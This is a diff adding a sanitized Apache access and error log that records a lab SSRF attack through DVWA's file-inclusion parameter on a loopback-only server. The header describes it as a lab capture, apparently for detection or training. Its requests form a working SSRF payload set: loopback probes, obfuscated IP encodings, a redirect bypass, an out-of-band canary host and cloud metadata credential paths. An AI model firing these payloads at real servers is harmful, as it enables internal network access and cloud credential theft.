@@ -1,0 +1,61 @@
+# Scenario 07 — SSRF: REAL captured Apache access.log (sanitized)
+# Source: live rootless DVWA on this Kali box, Apache 2.4 + PHP 8.4 + MariaDB,
+#         bound to 127.0.0.1:8088 (loopback only, not network-exposed).
+# Captured: 2026-12-25. Vector: DVWA File Inclusion (?page=<url>) with
+#           allow_url_include=On -> the server performs a real server-side fetch.
+# Sanitization (lab hygiene): attacker source IP -> ATTACKER_IP; the DVWA host's
+#   own SSRF-induced loopback fetches (User-Agent "-") -> DVWA_HOST; absolute
+#   install path -> /var/www/html/dvwa; no real internal IPs/hostnames/VM config.
+#   Loopback addresses INSIDE the payloads are the SSRF targets and are kept.
+# Lab-safe target selection: only loopback services we control + the link-local
+#   metadata IP (169.254.169.254, unreachable here) were fired live. RFC1918 /
+#   real-LAN payloads (10.x, 192.168.x, 172.16.x) were deliberately NOT fired
+#   against the real network and remain methodology-only (see run-attack.sh).
+# Payloads are URL-encoded as sent by curl (e.g. %3A%2F%2F = ://); the target
+#   IP literals (127.0.0.1, 169.254.169.254, 2130706433) remain matchable.
+#
+# --- Apache access.log (combined) ---
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/login.php HTTP/1.1" 200 1761 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "POST /dvwa/login.php HTTP/1.1" 302 417 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/index.php HTTP/1.1" 200 6812 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/security.php HTTP/1.1" 200 5463 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "POST /dvwa/security.php HTTP/1.1" 302 460 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/security.php HTTP/1.1" 200 5546 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.0.0.1%3A9000%2Fssrf-canary HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+DVWA_HOST - - [25/Dec/2026:17:57:03 -0500] "GET / HTTP/1.1" 404 416 "-" "-"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.0.0.1%3A8088%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.0.0.1%3A33306%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.0.0.1%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F2130706433%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.1%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F%5B%3A%3A1%5D%3A8088%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+DVWA_HOST - - [25/Dec/2026:17:57:03 -0500] "GET / HTTP/1.1" 404 416 "-" "-"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F0.0.0.0%3A8088%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:03 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:08 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2Fiam%2Fsecurity-credentials%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:13 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F2852039166%2Flatest%2Fmeta-data%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:18 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:18 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F1798239438.oob.example%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+ATTACKER_IP - - [25/Dec/2026:17:57:18 -0500] "GET /dvwa/vulnerabilities/fi/?page=http%3A%2F%2F127.0.0.1%3A9000%2Fredirect%3Fto%3Dhttp%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F HTTP/1.1" 200 3975 "-" "curl/8.24.0-rc2"
+#
+# --- Apache error.log excerpt (sanitized) — proof the server actually made the
+#     outbound/internal requests (server-side fetch outcomes per payload) ---
+# [Fri Dec 25 17:57:03.208635 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.0.0.1:9000/ssrf-canary): Failed to open stream: HTTP request failed! HTTP/1.0 404 File not found\r\n in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.218911 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.0.0.1:8088/): Failed to open stream: HTTP request failed! HTTP/1.1 404 Not Found\r\n in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.228459 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.0.0.1:33306/): Failed to open stream: HTTP invalid response format (no colon in header line)!&lt;br /&gt;\nHTTP request failed! ` in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.237624 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.0.0.1/): Failed to open stream: Connection refused in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.246705 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://2130706433/): Failed to open stream: Connection refused in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.255920 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.1/): Failed to open stream: Connection refused in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.265649 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://[::1]:8088/): Failed to open stream: Connection refused in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:03.275258 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://0.0.0.0:8088/): Failed to open stream: HTTP request failed! HTTP/1.1 404 Not Found\r\n in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:08.290567 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://169.254.169.254/latest/meta-data/): Failed to open stream: Connection timed out in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:13.328136 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://169.254.169.254/latest/meta-data/iam/security-credentials/): Failed to open stream: Connection timed out in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:18.350942 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://2852039166/latest/meta-data/): Failed to open stream: Connection timed out in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:18.413001 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://metadata.google.internal/computeMetadata/v1/): Failed to open stream: php_network_getaddresses: getaddrinfo for metadata.google.internal failed: Name or service not known in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:18.514175 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://1798239438.oob.example/): Failed to open stream: php_network_getaddresses: getaddrinfo for 1798239438.oob.example failed: Name or service not known in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+# [Fri Dec 25 17:57:18.552841 2026] [php:warn] [pid PID:tid TID] [client ATTACKER_IP] PHP Warning:  include(http://127.0.0.1:9000/redirect?to=http://169.254.169.254/latest/meta-data/): Failed to open stream: HTTP request failed! HTTP/1.0 404 File not found\r\n in /var/www/html/dvwa/vulnerabilities/fi/index.php on line 36
+#
+# --- Out-of-band listener (127.0.0.1:9000) — confirms the server-side fetch
+#     landed on the attacker-controlled canary (real outbound SSRF) ---
+# DVWA_HOST - - [25/Dec/2026 17:57:03] "GET /ssrf-canary HTTP/1.1" 404 -
+# DVWA_HOST - - [25/Dec/2026 17:57:18] "GET /redirect?to=http://169.254.169.254/latest/meta-data/ HTTP/1.1" 404 -
